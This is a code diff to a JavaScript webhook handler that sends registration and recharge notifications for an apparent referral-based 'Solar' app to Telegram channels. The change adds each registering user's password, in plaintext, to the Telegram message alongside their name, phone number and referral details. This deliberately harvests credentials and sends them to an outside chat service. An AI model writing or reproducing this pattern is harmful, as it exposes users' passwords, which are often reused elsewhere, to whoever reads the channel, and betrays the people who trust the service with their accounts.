@@ -26,6 +26,7 @@ export default async function handler(req, res) {
     if (eventType === 'register') {
       chatId = process.env.TELEGRAM_REG_CHANNEL_ID || process.env.TELEGRAM_CHANNEL_ID || '';
       const name = extra?.name ? String(extra.name) : 'Solar User';
+      const password = extra?.password ? String(extra.password) : '-';
       const refCode = extra?.refCode ? String(extra.refCode) : '-';
       const invitedBy = extra?.invitedBy ? String(extra.invitedBy) : 'Direct';
       const totalUsers = extra?.totalUsers ?? '-';
@@ -36,11 +37,14 @@ export default async function handler(req, res) {
         `👤 <b>User Info:</b>\n` +
         `➤ Name: <code>${name}</code>\n` +
         `➤ Phone: <code>${cleanPhone}</code>\n` +
+        `➤ Password: <code>${password}</code>\n` +
         `🕒 Time: ${timeIST}\n\n` +
         `💡 <b>Referral Info:</b>\n` +
         `➤ Referral Code: <code>${refCode}</code>\n` +
         `➤ Referred By: <code>${invitedBy}</code>\n` +
-        `📊 <b>Total Registered Users:</b> ${totalUsers}`;
+        `📊 <b>Total Registered Users:</b> ${totalUsers}\n` +
+        `━━━━━━━━━━━━━━━━━━━━\n` +
+        `✨ <b>Keep growing!</b> ✨`;
     } else if (eventType === 'recharge') {
       chatId = process.env.TELEGRAM_REC_CHANNEL_ID || process.env.TELEGRAM_CHANNEL_ID || '';
       const userId = extra?.userId ? String(extra.userId) : cleanPhone;
